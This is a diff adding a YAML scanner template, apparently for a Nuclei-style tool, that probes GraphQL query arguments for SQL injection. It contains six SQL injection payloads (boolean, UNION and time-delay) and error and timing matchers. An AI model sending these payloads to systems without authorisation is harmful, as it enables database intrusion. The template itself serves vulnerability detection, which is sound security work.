@@ -1,0 +1,39 @@
+id: sqli-graphql
+
+info:
+  name: 'SQL Injection via GraphQL Queries'
+  severity: 'high'
+  description: |
+    GraphQL 리졸버가 입력값을 SQL로 변환할 때 발생하는 SQLi 탐지.
+    쿼리 인자(argument)에 SQL 페이로드를 삽입.
+
+definition:
+  method: ['POST']
+  position: ['body']
+
+payloads:
+  - "1' OR '1'='1"
+  - "1 OR 1=1--"
+  - "1' AND SLEEP(5)--"
+  - "1 UNION SELECT NULL--"
+  - "'; WAITFOR DELAY '0:0:5'--"
+  - "1' AND 1=1--"
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'warning: mysql'
+      - 'ora-'
+      - 'unclosed quotation mark'
+      - 'syntax error'
+      - 'sql error'
+
+  - type: time
+    delay: 5
+
+  - type: status
+    status:
+      - 500
